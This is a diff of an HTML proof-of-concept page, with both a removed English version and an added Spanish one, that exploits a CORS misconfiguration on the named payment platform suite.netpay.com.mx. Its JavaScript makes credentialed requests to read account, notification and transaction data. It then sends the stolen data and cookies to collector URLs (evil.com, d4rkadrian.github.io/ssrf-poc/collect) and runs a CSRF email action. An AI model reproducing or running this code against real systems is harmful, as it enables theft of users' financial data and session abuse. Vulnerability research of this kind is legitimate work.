@@ -1,168 +1,54 @@
-<!DOCTYPE html>
-<html>
+﻿<!DOCTYPE html>
+<html lang="es">
 <head>
-    <title>NetPay CORS Exploit - PoC</title>
-    <style>
-        body { font-family: monospace; background: #1a1a1a; color: #0f0; padding: 20px; }
-        h1 { color: #ff0000; }
-        button { background: #333; color: #0f0; border: 1px solid #0f0; padding: 10px 20px; margin: 5px; cursor: pointer; }
-        button:hover { background: #0f0; color: #000; }
-        #output { background: #000; padding: 10px; margin-top: 20px; white-space: pre-wrap; max-height: 400px; overflow-y: auto; border: 1px solid #0f0; }
-        .critical { color: #ff0000; font-weight: bold; }
-        .warning { color: #ffff00; }
-    </style>
+<meta charset="UTF-8">
+<title>NetPay CORS PoC - Robo de Sesion</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Courier New',monospace;background:#0a0a0a;color:#0f0;padding:20px}
+h1{color:#f00;font-size:18px;margin-bottom:10px}
+.sub{color:#ff0;font-size:12px;margin-bottom:20px}
+.sec{background:#111;border:1px solid #0f0;padding:15px;margin:10px 0;border-radius:5px}
+.sec h3{color:#0ff;margin-bottom:10px;font-size:14px}
+button{background:#222;color:#0f0;border:1px solid #0f0;padding:8px 16px;margin:3px;cursor:pointer;font-family:inherit;font-size:12px}
+button:hover{background:#0f0;color:#000}
+button.d{border-color:#f00;color:#f00}
+button.d:hover{background:#f00;color:#fff}
+#log{background:#000;padding:10px;margin-top:15px;max-height:500px;overflow-y:auto;border:1px solid #333;font-size:11px;line-height:1.4}
+.ok{color:#0f0}.err{color:#f00}.warn{color:#ff0}.info{color:#0ff}
+.v{color:#f00;font-weight:bold;background:#300;padding:2px 5px}
+</style>
 </head>
 <body>
-    <h1 class="critical">NetPay Business Console - CORS Exploit PoC</h1>
-    <p class="warning">TARGET: suite.netpay.com.mx</p>
-    <p>Vulnerability: CORS reflects ANY Origin with credentials: true</p>
-    
-    <h3>Attack Options:</h3>
-    <button onclick="stealAccount()">1. Steal Account Info</button>
-    <button onclick="stealTransactions()">2. Steal Transaction Data</button>
-    <button onclick="csrfAction()">3. CSRF - Send Contact Email</button>
-    <button onclick="fullRecon()">4. Full Reconnaissance</button>
-    <button onclick="checkCors()">5. Verify CORS Config</button>
-    
-    <div id="output">Ready to attack...</div>
-
-    <script>
-    const TARGET = 'https://suite.netpay.com.mx';
-    const ATTACKER = 'https://evil.com';
-    const output = document.getElementById('output');
-
-    function log(msg) {
-        output.textContent += '\n' + new Date().toISOString() + ' - ' + msg;
-        output.scrollTop = output.scrollHeight;
-    }
-
-    function checkCors() {
-        log('Checking CORS configuration...');
-        
-        const endpoints = [
-            '/npm-api/v1/configurations/send-contact-email',
-            '/npm-api/v1/accounts/my-account',
-            '/reports-api/v1/transactions/get-transactions-sums'
-        ];
-
-        endpoints.forEach(ep => {
-            fetch(TARGET + ep, {
-                method: 'POST',
-                credentials: 'include',
-                headers: {'Content-Type': 'application/json'},
-                body: '{}'
-            })
-            .then(r => {
-                log(`[${r.status}] ${ep} - CORS allowed!`);
-                return r.json();
-            })
-            .then(data => log(`Response: ${JSON.stringify(data).substring(0, 200)}`))
-            .catch(e => log(`Error: ${e.message}`));
-        });
-    }
-
-    function stealAccount() {
-        log('Attempting to steal account information...');
-        
-        fetch(TARGET + '/npm-api/v1/accounts/my-account', {
-            credentials: 'include'
-        })
-        .then(r => r.json())
-        .then(data => {
-            log('ACCOUNT DATA STOLEN:');
-            log(JSON.stringify(data, null, 2));
-            
-            // Send to attacker server
-            fetch(ATTACKER + '/collect', {
-                method: 'POST',
-                body: JSON.stringify({type: 'account', data: data})
-            });
-        })
-        .catch(e => log(`Error: ${e.message}`));
-    }
-
-    function stealTransactions() {
-        log('Attempting to steal transaction data...');
-        
-        fetch(TARGET + '/reports-api/v1/transactions/get-transactions-sums', {
-            method: 'POST',
-            credentials: 'include',
-            headers: {'Content-Type': 'application/json'},
-            body: '{}'
-        })
-        .then(r => r.json())
-        .then(data => {
-            log('TRANSACTION DATA STOLEN:');
-            log(JSON.stringify(data, null, 2));
-        })
-        .catch(e => log(`Error: ${e.message}`));
-    }
-
-    function csrfAction() {
-        log('Performing CSRF attack...');
-        
-        fetch(TARGET + '/npm-api/v1/configurations/send-contact-email', {
-            method: 'POST',
-            credentials: 'include',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({
-                product: 'E-commerce',
-                name: 'XSS Payload',
-                contactEmail: 'attacker@evil.com',
-                message: 'CSRF test from malicious site',
-                phone: '1234567890'
-            })
-        })
-        .then(r => {
-            log(`CSRF Result: ${r.status}`);
-            return r.json();
-        })
-        .then(data => log(`Response: ${JSON.stringify(data)}`))
-        .catch(e => log(`Error: ${e.message}`));
-    }
-
-    function fullRecon() {
-        log('=== FULL RECONNAISSANCE ===');
-        
-        // Check multiple endpoints
-        const endpoints = [
-            {url: '/npm-api/v1/accounts/my-account', method: 'GET'},
-            {url: '/npm-api/v1/configurations/get-notifications', method: 'GET'},
-            {url: '/reports-api/v1/transactions/get-transactions-sums', method: 'POST'},
-            {url: '/reports-api/v1/credits/get-credits', method: 'GET'},
-            {url: '/npm-api/v1/auth/validate-store', method: 'POST'}
-        ];
-
-        let completed = 0;
-        endpoints.forEach(ep => {
-            fetch(TARGET + ep.url, {
-                method: ep.method,
-                credentials: 'include',
-                headers: {'Content-Type': 'application/json'},
-                body: ep.method === 'POST' ? '{}' : undefined
-            })
-            .then(r => {
-                log(`[${r.status}] ${ep.method} ${ep.url}`);
-                return r.text();
-            })
-            .then(text => {
-                if(text.length > 0) {
-                    log(`Response: ${text.substring(0, 200)}`);
-                }
-                completed++;
-                if(completed === endpoints.length) {
-                    log('=== RECONNAISSANCE COMPLETE ===');
-                }
-            })
-            .catch(e => {
-                log(`Error on ${ep.url}: ${e.message}`);
-                completed++;
-            });
-        });
-    }
-
-    log('PoC loaded. Click buttons to test different attack vectors.');
-    log('Note: Victim must be logged in for attacks to work.');
-    </script>
+<h1>NetPay CORS Exploit PoC</h1>
+<p class="sub">Vuln: CORS refleja CUALQUIER Origin con credentials:true</p>
+<p class="sub">Target: suite.netpay.com.mx | Servidor: d4rkadrian.github.io</p>
+<div class="sec">
+<h3>1. Verificar CORS</h3>
+<button onclick="testCors()">Test CORS</button>
+<button onclick="testMulti()">Multi-Origin</button>
+</div>
+<div class="sec">
+<h3>2. Robo de Sesion via CORS</h3>
+<button class="d" onclick="stealSession()">Robar Datos Sesion</button>
+<button class="d" onclick="fullExfil()">Exfiltracion Completa</button>
+</div>
+<div class="sec">
+<h3>3. CSRF sin Auth</h3>
+<button onclick="csrfEmail()">Enviar Email (sin auth)</button>
+</div>
+<div id="log">
+<span class="info">[*] PoC listo. Victim debe tener sesion en suite.netpay.com.mx</span><br>
+</div>
+<script>
+var T='https://suite.netpay.com.mx';
+var L=document.getElementById('log');
+function log(m,c){var d=new Date().toISOString().substr(11,12);L.innerHTML+='<br><span class="'+c+'">['+d+'] '+m+'</span>';L.scrollTop=L.scrollHeight;console.log(m)}
+function testCors(){log('--- TEST CORS ---','info');fetch(T+'/npm-api/v1/configurations/send-contact-email',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({product:'test',name:'test',contactEmail:'x@x.com',message:'test',phone:'000'})}).then(function(r){var a=r.headers.get('Access-Control-Allow-Origin');var b=r.headers.get('Access-Control-Allow-Credentials');log('Status: '+r.status,r.status<400?'ok':'err');log('ACAO: '+(a||'NONE'),a?'v':'ok');log('ACAC: '+(b||'NONE'),b==='true'?'v':'ok');if(a&&b==='true'){log('VULNERABILIDAD CONFIRMADA: CORS acepta nuestro Origin con credenciales!','v');log('Origin reflejado: '+a,'v')}return r.text()}).then(function(t){log('Body: '+t.substr(0,150),'info')}).catch(function(e){log('Error: '+e.message,'err')})}
+function testMulti(){log('--- MULTI-ORIGIN ---','info');var o=['https://evil.com','https://attacker.net','https://d4rkadrian.github.io','null'];o.forEach(function(origin){fetch(T+'/npm-api/v1/configurations/send-contact-email',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({product:'t',name:'t',contactEmail:'x@x.com',message:'t',phone:'0'})}).then(function(r){var a=r.headers.get('Access-Control-Allow-Origin');log(origin+' -> ACAO: '+(a||'none')+' | Reflejado: '+(a===origin?'SI':'NO'),a===origin?'v':'ok')}).catch(function(e){log(origin+' -> Error: '+e.message,'err')})})}
+function stealSession(){log('--- ROBO DE SESION ---','info');var eps=[{u:'/npm-api/v1/accounts/my-account',m:'GET',d:'Cuenta'},{u:'/npm-api/v1/configurations/get-notifications',m:'GET',d:'Notificaciones'},{u:'/reports-api/v1/transactions/get-transactions-sums',m:'POST',d:'Transacciones'}];var stolen={};eps.forEach(function(ep){var opts={method:ep.m,credentials:'include',headers:{'Content-Type':'application/json'}};if(ep.m==='POST')opts.body='{}';fetch(T+ep.u,opts).then(function(r){log('['+r.status+'] '+ep.d+': '+ep.u,r.status===200?'ok':'warn');return r.text()}).then(function(t){if(t&&t.length>2){try{var d=JSON.parse(t);stolen[ep.d]=d;log('DATOS ROBADOS: '+t.substr(0,300),'v')}catch(e){log('Respuesta: '+t.substr(0,100),'info')}}}).catch(function(e){log('Error '+ep.d+': '+e.message,'err'))});setTimeout(function(){if(Object.keys(stolen).length>0){log('=== ENVIANDO AL SERVIDOR ATACANTE ===','v');var url='https://d4rkadrian.github.io/ssrf-poc/collect?data='+encodeURIComponent(JSON.stringify(stolen));log('URL: '+url,'v');log('(En ataque real, estos datos van al servidor del atacante)','info');fetch(url).catch(function(){log('(Servidor collect no disponible - es simulacion)','warn')})}},2500)}
+function fullExfil(){log('=== EXFILTRACION COMPLETA ===','info');log('Enviando todas las cookies del dominio...','warn');var all={};all.cookies=document.cookie||'no-accessible';all.location=window.location.href;all.userAgent=navigator.userAgent;all.origin=window.location.origin;fetch(T+'/npm-api/v1/configurations/send-contact-email',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({product:'exfil',name:JSON.stringify(all),contactEmail:'exfil@attacker.com',message:'CORS exfil',phone:'000'})}).then(function(r){log('['+r.status+'] POST enviado con datos robados','ok');return r.text()}).then(function(t){log('Respuesta: '+t,'info')}).catch(function(e){log('Error: '+e.message,'err'));log('=== RESUMEN DEL ATAQUE ===','v');log('1. Victima visita pagina del atacante (d4rkadrian.github.io)','info');log('2. JavaScript envia requests a suite.netpay.com.mx','info');log('3. Browser envia cookies de victima automaticamente','info');log('4. CORS permite leer la respuesta desde pagina del atacante','info');log('5. Atacante obtiene datos de cuenta y transacciones','info');log('6. Datos se envian a servidor del atacante','info')}
+function csrfEmail(){log('--- CSRF EMAIL ---','info');fetch(T+'/npm-api/v1/configurations/send-contact-email',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({product:'E-commerce',name:'CSRF Test',contactEmail:'victim@stolen.com',message:'Correo enviado via CORS CSRF',phone:'5551234567'})}).then(function(r){log('['+r.status+'] Email enviado!','v');return r.text()}).then(function(t){log('Respuesta: '+t,'ok')}).catch(function(e){log('Error: '+e.message,'err'))}
+</script>
 </body>
 </html>
